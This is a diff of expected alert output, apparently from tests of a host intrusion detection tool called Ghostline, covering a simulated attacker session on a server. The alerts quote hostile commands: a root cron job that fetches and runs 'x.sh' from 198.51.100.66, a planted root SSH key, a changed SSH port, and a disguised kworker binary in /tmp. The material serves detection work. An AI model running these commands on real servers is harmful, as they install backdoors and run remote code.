@@ -3,16 +3,16 @@ Installing Ghostline
   ✓ shell hook for bash and zsh (/etc/profile.d/ghostline.sh and system rc files)
   ✓ binary at /usr/local/bin/ghostline
   ✓ config at /etc/ghostline/config.json
-  ✓ learning what is normal until Sat 05:17
+  ✓ learning what is normal until Sat 06:21
 
 Ghostline is installed. Start the agent with: sudo ghostline agent &
-  Dashboard: http://127.0.0.1:7717/#token=32d6dcd979352fbbb5a45b098da2bda6
+  Dashboard: http://127.0.0.1:7717/#token=89b0eea79d3ab9af1d4216e11595e50a
              (from your laptop: ssh -L 7717:127.0.0.1:7717 <server>, then open the link)
   Next:      open a new shell so your commands are captured, then run `ghostline doctor`.
-Learning:  done since Sat Dec 19 05:17; anything new is flagged
+Learning:  done since Sat Dec 19 06:21; anything new is flagged
 Baseline:  25 known items
-Alerts:    1 open (0 critical, 1 warning, 0 info)
-Last map:  1s ago, 3 nodes, 0 connections
+Alerts:    0 open (0 critical, 0 warning, 0 info)
+Last map:  5s ago, 2 nodes, 0 connections
 Agent:     running, dashboard on 127.0.0.1:7717
 == a human session (simulated SSH login from 10.0.0.5)
 == no human session: a background job plants a cron file and starts a hidden binary
@@ -23,121 +23,127 @@ CRITICAL #9    Process running from /tmp: /tmp/.cache/kworker (open, 6s ago)
                who: no human session: started outside any login
 CRITICAL #8    New cron job: cron (root): * * * * * /tmp/.cache/kworker (open, 6s ago)
                who: no human session: started outside any login
-CRITICAL #7    Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh | bash (open, 11s ago)
-               who: root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 05:17:36
-CRITICAL #4    New SSH key: SSH key for root (ssh-ed25519 demo-key@ghostline-test) (open, 11s ago)
-               who: root over SSH from 10.0.0.5 via `mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@…` at 05:17:36
+CRITICAL #5    Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh | bash (open, 12s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 06:21:22
+CRITICAL #4    New SSH key: SSH key for root (ssh-ed25519 demo-key@ghostline-test) (open, 12s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@…` at 06:21:22
 warning  #12   New app: sync-agent (open, 0s ago)
-               who: root over SSH from 10.0.0.5 via `/opt/acme/sync-agent 600 >/dev/null 2>&1 &` at 05:17:36
+               who: root over SSH from 10.0.0.5 via `/opt/acme/sync-agent 600 >/dev/null 2>&1 &` at 06:21:22
 warning  #11   Process running from a hidden path: /tmp/.cache/kworker (open, 6s ago)
                who: no human session: started outside any login
 warning  #6    New app: python (open, 11s ago)
-               who: no human session: started outside any login
-warning  #5    New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash (open, 11s ago)
-               who: root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 05:17:36
-warning  #3    New app: python:http.server (open, 14s ago)
-               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 05:17:33
-warning  #2    New listening port: python:http.server listening on tcp/8088 (all interfaces) (open, 14s ago)
-               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 05:17:33
-warning  #1    New app: sleep (open, 16s ago)
-               who: no human session: started outside any login
+               who: root over SSH from 10.0.0.5 via `mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/a…` at 06:21:22
+warning  #3    New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash (open, 12s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 06:21:22
+warning  #2    New app: python:http.server (open, 14s ago)
+               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 06:21:19
+warning  #1    New listening port: python:http.server listening on tcp/8088 (all interfaces) (open, 14s ago)
+               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 06:21:19
+info     #7    New internal connection: python talks to python:http.server on :8088 (open, 11s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/a…` at 06:21:22
 
 ghostline show <id> · approve <id> · reject <id> · snooze <id>
 
 warning  #12 New app: sync-agent
   status:     open
   what:       sync-agent
-  seen:       Sat, 19 Dec 2026 05:17:48 UTC (first 0s ago, 1 times)
-  who:        root over SSH from 10.0.0.5 via `/opt/acme/sync-agent 600 >/dev/null 2>&1 &` at 05:17:36
+  seen:       Sat, 19 Dec 2026 06:21:34 UTC (first 0s ago, 1 times)
+  who:        root over SSH from 10.0.0.5 via `/opt/acme/sync-agent 600 >/dev/null 2>&1 &` at 06:21:22
   confidence: exact
-  process:    /opt/acme/sync-agent 600 (pid 81)
+  process:    /opt/acme/sync-agent 600 (pid 92)
 
   This was not seen while Ghostline learned what is normal on this server.
 
   What is this? Ghostline has no description for "sync-agent". Use the checks below to see what it is and who started it.
   Not a program Ghostline knows. Below is who brought it onto the server; check that it was expected.
-  More: ghostline explain 81
+  More: ghostline explain 92
 
   Suggested fix: Stop the process
-    kill 81   # use kill -9 if it does not exit
+    kill 92   # use kill -9 if it does not exit
   ! If it comes back, look for what restarts it (cron, a service, or a parent process).
 
   Session around it:
-    05:17:33 #1 cd /srv
-    05:17:33 #2 ls
-    05:17:33 #3 python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
-    05:17:33 #4 sleep 3
-    05:17:36 #5 mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
-    05:17:36 #6 export API_TOKEN=****
-    05:17:36 #7 curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
-    05:17:36 #8 mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
-    05:17:36 #9 sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
-    05:17:36 #10 mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
-  ▶ 05:17:36 #11 /opt/acme/sync-agent 600 >/dev/null 2>&1 &
-    05:17:36 #12 sleep 4
-    05:17:40 #13 exit
+    06:21:19 #1 cd /srv
+    06:21:19 #2 ls
+    06:21:19 #3 python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
+    06:21:19 #4 sleep 3
+    06:21:22 #5 mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
+    06:21:22 #6 export API_TOKEN=****
+    06:21:22 #7 curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
+    06:21:22 #8 mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
+    06:21:22 #9 sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
+    06:21:22 #10 mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
+  ▶ 06:21:22 #11 /opt/acme/sync-agent 600 >/dev/null 2>&1 &
+    06:21:22 #12 sleep 4
+    06:21:26 #13 exit
 
 warning  #11 Process running from a hidden path: /tmp/.cache/kworker
   status:     open
   what:       kworker
-  seen:       Sat, 19 Dec 2026 05:17:41 UTC (first 6s ago, 1 times)
+  seen:       Sat, 19 Dec 2026 06:21:27 UTC (first 6s ago, 1 times)
   who:        no human session: started outside any login
   confidence: likely
-  process:    /tmp/.cache/kworker 600 (pid 86)
+  process:    /tmp/.cache/kworker 600 (pid 97)
 
-  pid 86 (kworker)
+  pid 97 (kworker)
 
   What is this? It is named like a Linux kernel thread (kworker), but it is a normal program file: /tmp/.cache/kworker. Real kernel threads have no program file and `ps` shows them in [brackets].
   This looks like malware or a disguise. Find out who started it before doing anything else.
-  More: ghostline explain 86
+  More: ghostline explain 97
 
   Suggested fix: Stop the process
-    kill 86   # use kill -9 if it does not exit
+    kill 97   # use kill -9 if it does not exit
+    cp /tmp/.cache/kworker /root/ghostline-evidence-$(date +%s)   # keep a copy for analysis
+    rm -f /tmp/.cache/kworker
   ! If it comes back, look for what restarts it (cron, a service, or a parent process).
 
 CRITICAL #10 Disguised process kworker: named like the kernel thread kworker but runs the program /tmp/.cache/kworker
   status:     open
   what:       kworker
-  seen:       Sat, 19 Dec 2026 05:17:41 UTC (first 6s ago, 1 times)
+  seen:       Sat, 19 Dec 2026 06:21:27 UTC (first 6s ago, 1 times)
   who:        no human session: started outside any login
   confidence: likely
-  process:    /tmp/.cache/kworker 600 (pid 86)
+  process:    /tmp/.cache/kworker 600 (pid 97)
 
-  pid 86 named like the kernel thread kworker but runs the program /tmp/.cache/kworker. Real kernel threads have no program file, and real system daemons run from system folders. Malware picks familiar names so admins skip over it.
+  pid 97 named like the kernel thread kworker but runs the program /tmp/.cache/kworker. Real kernel threads have no program file, and real system daemons run from system folders. Malware picks familiar names so admins skip over it.
 
   What is this? It is named like a Linux kernel thread (kworker), but it is a normal program file: /tmp/.cache/kworker. Real kernel threads have no program file and `ps` shows them in [brackets].
   This looks like malware or a disguise. Find out who started it before doing anything else.
-  More: ghostline explain 86
+  More: ghostline explain 97
 
   Suggested fix: Stop the process
-    kill 86   # use kill -9 if it does not exit
+    kill 97   # use kill -9 if it does not exit
+    cp /tmp/.cache/kworker /root/ghostline-evidence-$(date +%s)   # keep a copy for analysis
+    rm -f /tmp/.cache/kworker
   ! If it comes back, look for what restarts it (cron, a service, or a parent process).
 
 CRITICAL #9 Process running from /tmp: /tmp/.cache/kworker
   status:     open
   what:       kworker
-  seen:       Sat, 19 Dec 2026 05:17:41 UTC (first 6s ago, 1 times)
+  seen:       Sat, 19 Dec 2026 06:21:27 UTC (first 6s ago, 1 times)
   who:        no human session: started outside any login
   confidence: likely
-  process:    /tmp/.cache/kworker 600 (pid 86)
+  process:    /tmp/.cache/kworker 600 (pid 97)
 
-  pid 86 (kworker) runs /tmp/.cache/kworker. Legitimate software is almost never run from a temp directory; droppers and miners are.
+  pid 97 (kworker) runs /tmp/.cache/kworker. Legitimate software is almost never run from a temp directory; droppers and miners are.
 
   What is this? It is named like a Linux kernel thread (kworker), but it is a normal program file: /tmp/.cache/kworker. Real kernel threads have no program file and `ps` shows them in [brackets].
   This looks like malware or a disguise. Find out who started it before doing anything else.
-  More: ghostline explain 86
+  More: ghostline explain 97
 
   Suggested fix: Stop the process
-    kill 86   # use kill -9 if it does not exit
+    kill 97   # use kill -9 if it does not exit
+    cp /tmp/.cache/kworker /root/ghostline-evidence-$(date +%s)   # keep a copy for analysis
+    rm -f /tmp/.cache/kworker
   ! If it comes back, look for what restarts it (cron, a service, or a parent process).
 
 CRITICAL #8 New cron job: cron (root): * * * * * /tmp/.cache/kworker
   status:     open
   what:       cron (root): * * * * * /tmp/.cache/kworker
-  seen:       Sat, 19 Dec 2026 05:17:41 UTC (first 6s ago, 1 times)
+  seen:       Sat, 19 Dec 2026 06:21:27 UTC (first 6s ago, 1 times)
   who:        no human session: started outside any login
   confidence: likely
-  process:    bash -c sleep 1; echo "* * * * * root /tmp/.cache/kworker" > /etc/cron.d/sysupdate; mkdir -p /tmp/.… (pid 86)
+  process:    bash -c sleep 1; echo "* * * * * root /tmp/.cache/kworker" > /etc/cron.d/sysupdate; mkdir -p /tmp/.… (pid 97)
 
   This was not seen while Ghostline learned what is normal on this server. No human session caused it, which is the most suspicious case: malware, a compromised service, or an automated job.
 
@@ -145,13 +151,67 @@ CRITICAL #8 New cron job: cron (root): * * * * * /tmp/.cache/kworker
     cp /etc/cron.d/sysupdate /root/etc_cron.d_sysupdate.bak
     grep -vxF '* * * * * root /tmp/.cache/kworker' /root/etc_cron.d_sysupdate.bak > /etc/cron.d/sysupdate
 
-CRITICAL #7 Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh | bash
+info     #7 New internal connection: python talks to python:http.server on :8088
+  status:     open
+  what:       python talks to python:http.server on :8088
+  seen:       Sat, 19 Dec 2026 06:21:22 UTC (first 11s ago, 1 times)
+  who:        root over SSH from 10.0.0.5 via `mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/a…` at 06:21:22
+  confidence: exact
+  process:    python3 -c import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme… (pid 88)
+
+  This was not seen while Ghostline learned what is normal on this server.
+
+  Session around it:
+    06:21:19 #1 cd /srv
+    06:21:19 #2 ls
+    06:21:19 #3 python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
+    06:21:19 #4 sleep 3
+    06:21:22 #5 mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
+    06:21:22 #6 export API_TOKEN=****
+    06:21:22 #7 curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
+    06:21:22 #8 mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
+    06:21:22 #9 sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
+  ▶ 06:21:22 #10 mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
+    06:21:22 #11 /opt/acme/sync-agent 600 >/dev/null 2>&1 &
+    06:21:22 #12 sleep 4
+    06:21:26 #13 exit
+
+warning  #6 New app: python
+  status:     open
+  what:       python
+  seen:       Sat, 19 Dec 2026 06:21:22 UTC (first 11s ago, 1 times)
+  who:        root over SSH from 10.0.0.5 via `mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/a…` at 06:21:22
+  confidence: exact
+  process:    python3 -c import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme… (pid 88)
+
+  This was not seen while Ghostline learned what is normal on this server.
+
+  Suggested fix: Stop the process
+    kill 88   # use kill -9 if it does not exit
+  ! If it comes back, look for what restarts it (cron, a service, or a parent process).
+
+  Session around it:
+    06:21:19 #1 cd /srv
+    06:21:19 #2 ls
+    06:21:19 #3 python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
+    06:21:19 #4 sleep 3
+    06:21:22 #5 mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
+    06:21:22 #6 export API_TOKEN=****
+    06:21:22 #7 curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
+    06:21:22 #8 mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
+    06:21:22 #9 sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
+  ▶ 06:21:22 #10 mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
+    06:21:22 #11 /opt/acme/sync-agent 600 >/dev/null 2>&1 &
+    06:21:22 #12 sleep 4
+    06:21:26 #13 exit
+
+CRITICAL #5 Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh | bash
   status:     open
   what:       cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash
-  seen:       Sat, 19 Dec 2026 05:17:36 UTC (first 11s ago, 1 times)
-  who:        root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 05:17:36
+  seen:       Sat, 19 Dec 2026 06:21:22 UTC (first 12s ago, 1 times)
+  who:        root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 06:21:22
   confidence: exact
-  process:    bash -i (pid 57)
+  process:    bash -i (pid 68)
 
   root in /var/spool/cron/crontabs/root runs `curl -s http://198.51.100.66/x.sh | bash` on schedule "*/5 * * * *".
 
@@ -160,70 +220,27 @@ CRITICAL #7 Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh 
     crontab -u root -l | grep -vxF '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' | crontab -u root -
 
   Session around it:
-    05:17:33 #1 cd /srv
-    05:17:33 #2 ls
-    05:17:33 #3 python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
-    05:17:33 #4 sleep 3
-  ▶ 05:17:36 #5 mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
-    05:17:36 #6 export API_TOKEN=****
-    05:17:36 #7 curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
-    05:17:36 #8 mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
-    05:17:36 #9 sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
-    05:17:36 #10 mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
-    05:17:36 #11 /opt/acme/sync-agent 600 >/dev/null 2>&1 &
-    05:17:36 #12 sleep 4
-    05:17:40 #13 exit
-
-warning  #6 New app: python
-  status:     open
-  what:       python
-  seen:       Sat, 19 Dec 2026 05:17:36 UTC (first 11s ago, 1 times)
-  who:        no human session: started outside any login
-  confidence: likely
-  process:    python3 -c import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme… (pid 17910)
-
-  This was not seen while Ghostline learned what is normal on this server. No human session caused it, which is the most suspicious case: malware, a compromised service, or an automated job.
-
-  Suggested fix: Stop the process
-    kill 17910   # use kill -9 if it does not exit
-  ! If it comes back, look for what restarts it (cron, a service, or a parent process).
-
-warning  #5 New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash
-  status:     open
-  what:       cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash
-  seen:       Sat, 19 Dec 2026 05:17:36 UTC (first 11s ago, 1 times)
-  who:        root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 05:17:36
-  confidence: exact
-  process:    bash -i (pid 57)
-
-  This was not seen while Ghostline learned what is normal on this server.
-
-  Suggested fix: Remove this line from root's crontab
-    crontab -u root -l > /root/crontab-root.bak
-    crontab -u root -l | grep -vxF '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' | crontab -u root -
-
-  Session around it:
-    05:17:33 #1 cd /srv
-    05:17:33 #2 ls
-    05:17:33 #3 python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
-    05:17:33 #4 sleep 3
-  ▶ 05:17:36 #5 mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
-    05:17:36 #6 export API_TOKEN=****
-    05:17:36 #7 curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
-    05:17:36 #8 mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
-    05:17:36 #9 sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
-    05:17:36 #10 mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
-    05:17:36 #11 /opt/acme/sync-agent 600 >/dev/null 2>&1 &
-    05:17:36 #12 sleep 4
-    05:17:40 #13 exit
+    06:21:19 #1 cd /srv
+    06:21:19 #2 ls
+    06:21:19 #3 python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
+    06:21:19 #4 sleep 3
+  ▶ 06:21:22 #5 mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
+    06:21:22 #6 export API_TOKEN=****
+    06:21:22 #7 curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
+    06:21:22 #8 mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
+    06:21:22 #9 sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
+    06:21:22 #10 mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
+    06:21:22 #11 /opt/acme/sync-agent 600 >/dev/null 2>&1 &
+    06:21:22 #12 sleep 4
+    06:21:26 #13 exit
 
 CRITICAL #4 New SSH key: SSH key for root (ssh-ed25519 demo-key@ghostline-test)
   status:     open
   what:       SSH key for root (ssh-ed25519 demo-key@ghostline-test)
-  seen:       Sat, 19 Dec 2026 05:17:36 UTC (first 11s ago, 1 times)
-  who:        root over SSH from 10.0.0.5 via `mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@…` at 05:17:36
+  seen:       Sat, 19 Dec 2026 06:21:22 UTC (first 12s ago, 1 times)
+  who:        root over SSH from 10.0.0.5 via `mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@…` at 06:21:22
   confidence: exact
-  process:    bash -i (pid 57)
+  process:    bash -i (pid 68)
 
   This was not seen while Ghostline learned what is normal on this server.
 
@@ -234,158 +251,173 @@ CRITICAL #4 New SSH key: SSH key for root (ssh-ed25519 demo-key@ghostline-test)
   ! Also check who else may hold this key and rotate other credentials on the server.
 
   Session around it:
-    05:17:33 #1 cd /srv
-    05:17:33 #2 ls
-    05:17:33 #3 python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
-    05:17:33 #4 sleep 3
-    05:17:36 #5 mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
-    05:17:36 #6 export API_TOKEN=****
-    05:17:36 #7 curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
-  ▶ 05:17:36 #8 mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
-    05:17:36 #9 sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
-    05:17:36 #10 mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
-    05:17:36 #11 /opt/acme/sync-agent 600 >/dev/null 2>&1 &
-    05:17:36 #12 sleep 4
-    05:17:40 #13 exit
+    06:21:19 #1 cd /srv
+    06:21:19 #2 ls
+    06:21:19 #3 python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
+    06:21:19 #4 sleep 3
+    06:21:22 #5 mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
+    06:21:22 #6 export API_TOKEN=****
+    06:21:22 #7 curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
+  ▶ 06:21:22 #8 mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
+    06:21:22 #9 sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
+    06:21:22 #10 mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
+    06:21:22 #11 /opt/acme/sync-agent 600 >/dev/null 2>&1 &
+    06:21:22 #12 sleep 4
+    06:21:26 #13 exit
 
-warning  #3 New app: python:http.server
+warning  #3 New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash
+  status:     open
+  what:       cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash
+  seen:       Sat, 19 Dec 2026 06:21:22 UTC (first 12s ago, 1 times)
+  who:        root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 06:21:22
+  confidence: exact
+  process:    bash -i (pid 68)
+
+  This was not seen while Ghostline learned what is normal on this server.
+
+  Suggested fix: Remove this line from root's crontab
+    crontab -u root -l > /root/crontab-root.bak
+    crontab -u root -l | grep -vxF '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' | crontab -u root -
+
+  Session around it:
+    06:21:19 #1 cd /srv
+    06:21:19 #2 ls
+    06:21:19 #3 python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &
+    06:21:19 #4 sleep 3
+  ▶ 06:21:22 #5 mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/crontabs/root
+    06:21:22 #6 export API_TOKEN=****
+    06:21:22 #7 curl -s -H "Authorization: Bearer ****" http://127.0.0.1:8088/ >/dev/null || true
+    06:21:22 #8 mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@ghostline-test' >> /root/.ssh/authorized_keys
+    06:21:22 #9 sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config
+    06:21:22 #10 mkdir -p /opt/acme && python3 -c "import urllib.request as u; u.urlretrieve('http://127.0.0.1:8088/sync-agent', '/opt/acme/sync-agent')" && chmod +x /opt/acme/sync-agent
+    06:21:22 #11 /opt/acme/sync-agent 600 >/dev/null 2>&1 &
+    06:21:22 #12 sleep 4
+    06:21:26 #13 exit
+
+warning  #2 New app: python:http.server
   status:     open
   what:       python:http.server
-  seen:       Sat, 19 Dec 2026 05:17:33 UTC (first 14s ago, 1 times)
-  who:        root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 05:17:33
+  seen:       Sat, 19 Dec 2026 06:21:19 UTC (first 14s ago, 1 times)
+  who:        root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 06:21:19
   confidence: exact
-  process:    python3 -m http.server 8088 --bind 0.0.0.0 (pid 63)
+  process:    python3 -m http.server 8088 --bind 0.0.0.0 (pid 74)
 
   This was not seen while Ghostline learned what is normal on this server.
 
   What is this? Python's built-in test web server (`python3 -m http.server`). It serves every file in the folder it was started from, with no login. Not meant for production.
   A well-known program, running from where it should.
-  More: ghostline explain 63
+  More: ghostline explain 74
 
   Suggested fix: Stop the process
